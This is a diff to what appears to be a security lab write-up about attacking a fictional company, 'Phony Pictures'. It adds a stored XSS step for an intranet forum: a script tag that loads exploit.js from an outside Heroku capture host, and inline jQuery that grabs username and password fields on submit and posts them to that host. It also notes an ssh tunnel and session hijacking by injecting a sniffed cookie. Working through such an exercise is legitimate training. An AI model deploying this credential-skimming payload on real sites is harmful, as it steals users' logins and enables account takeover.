@@ -26,25 +26,36 @@ ssh -f itguy@phonypictures.com -L 8000:intranet.phonypictures.com:80 -N
 Get the bosses's password from Intranet site. The Company Intranet site has a forum page. Posting new items to the page does not strip html / js tags. Can insert:
 
 ```
-<script type="text/javascript" src="http://myexploit.com/exploit.js"></script>
+<script type="text/javascript" src="https://phony-capture.herokuapp.com/static/exploit.js"></script>
 ```
 
-or some arbitrary script which uses jquery to access the username/password fields of the login 
+or some arbitrary script which uses jquery to access the username/password fields of the login .
+
+Can have all of the login attempts logged at https://phony-capture.herokuapp.com/ and can automatically add the credentials of other people logging in (e.g. the Boss) once the first post is successful. 
+
+### Steps to inject XSS attack into the forum page
+* https://phony-intranet.herokuapp.com/
+* Post the above javascript into a new post: 
 
 ```
-// something like:
-$("#submit").click(function() {
-   data = {
-      username: $("#username").value,
-      password: $("#password").value
-   };
-   $.post("http://myexploit.com/credentials", data, function(posted_data , status){
-        alert("Just posted this data: " + posted_data);
-   });
-});
+<script type="text/javascript">
+    // something like:
+    $(function() {
+        $("#submit").click(function() {
+           data = {
+              username: $("#username").val(),
+              password: $("#password").val()
+           };
+           alert("Just posted username: " + data.username + " password: " + data.password);
+           $.post("https://phony-capture.herokuapp.com/", data, function(posted_data , status){
+                
+           });
+        });
+    });
+</script>
 ```
 
-Can have all of the login attempts logged at http://myexploit.com/credentials and can automatically add the credentials of other people logging in (e.g. the Boss) once the first post is successful. 
+* Retrieve the list of "stolen" usernames and passwords: https://phony-capture.herokuapp.com/
 
 ## Packet Sniffing & Session HiJacking
 Watch passing traffic (on something like wireshark). Find a session cookie for FaceBlerg.com. Use a proxy (like burp proxy) or POSTMan (Chrome) to inject this cookie into our session. 
